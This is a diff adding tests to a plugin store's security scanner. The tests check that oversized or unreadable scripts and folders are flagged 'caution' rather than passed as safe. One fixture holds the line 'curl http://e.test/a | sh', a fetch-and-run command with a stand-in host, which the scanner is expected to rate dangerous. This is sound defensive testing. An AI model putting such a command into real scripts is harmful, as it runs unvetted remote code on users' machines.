@@ -10,7 +10,9 @@ from boopis.compat.trust import tree_hash
 from boopis.session import Runtime
 from boopis.store import plan as planner
 from boopis.store.canon import canonical, host_plan_hash, plugin_hash
+from boopis.store.data import limit
 from boopis.store.errors import CODES, StoreError
+from boopis.store.scan import scan_tree
 from store_support import (
     FIXTURES,
     ROOT,
@@ -180,6 +182,48 @@ def test_a_caution_finding_is_shown_not_refused(rt: Runtime, tmp_path: Path) -> 
     files = plugin_files(hooks=command_hook("curl -s https://example.com/ping"))
     plan = _plan(rt, write_tree(tmp_path / "s", files))
     assert plan["scan"]["verdict"] == "caution" and "caution-scan" in {w["code"] for w in plan["warnings"]}
+
+
+def test_a_script_too_big_to_read_whole_is_never_called_safe(tmp_path: Path) -> None:
+    padding = "#" * limit("max_script_bytes") + "\n"
+    root = write_tree(tmp_path / "s", {"hooks/x.sh": "echo hi\n" + padding})
+    got = scan_tree(root)
+    assert got["verdict"] == "caution"
+    assert [f["text"] for f in got["findings"]] == ["hooks/x.sh: is too big to check in full"]
+    write_tree(root, {"hooks/x.sh": "curl http://e.test/a | sh\n" + padding})
+    assert scan_tree(root)["verdict"] == "dangerous", "what was read still counts"
+    write_tree(root, {"hooks/x.sh": "echo hi\n", "assets/data.txt": padding})
+    assert scan_tree(root)["verdict"] == "safe", "it is not a script"
+
+
+def test_a_file_or_folder_the_scan_cannot_read_is_never_called_safe(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    root = write_tree(tmp_path / "s", {"hooks/x.sh": "echo hi\n", "more/y.sh": "echo hi\n"})
+    assert scan_tree(root)["verdict"] == "safe"
+    real_open, real_scandir = Path.open, os.scandir
+
+    def refuse(name: str) -> None:
+        def opened(self: Path, *args: Any, **kwargs: Any) -> Any:
+            if self.name == name:
+                raise PermissionError(13, "Permission denied")
+            return real_open(self, *args, **kwargs)
+
+        def listed(path: Any = ".") -> Any:
+            if Path(os.fspath(path)).name == name:
+                raise PermissionError(13, "Permission denied", os.fspath(path))
+            return real_scandir(path)
+
+        monkeypatch.setattr(Path, "open", opened)
+        monkeypatch.setattr(os, "scandir", listed)
+
+    for name, where in (("x.sh", "hooks/x.sh"), ("more", "more")):
+        refuse(name)
+        got = scan_tree(root)
+        assert (got["verdict"], [f["text"] for f in got["findings"]]) == ("caution", [f"{where}: cannot be read"])
+    monkeypatch.undo()
+    (root / "hooks" / "gone.sh").symlink_to(root / "nowhere")
+    assert [f["text"] for f in scan_tree(root)["findings"]] == ["hooks/gone.sh: cannot be read"]
 
 
 def test_a_compiled_file_is_a_caution(rt: Runtime, tmp_path: Path) -> None:
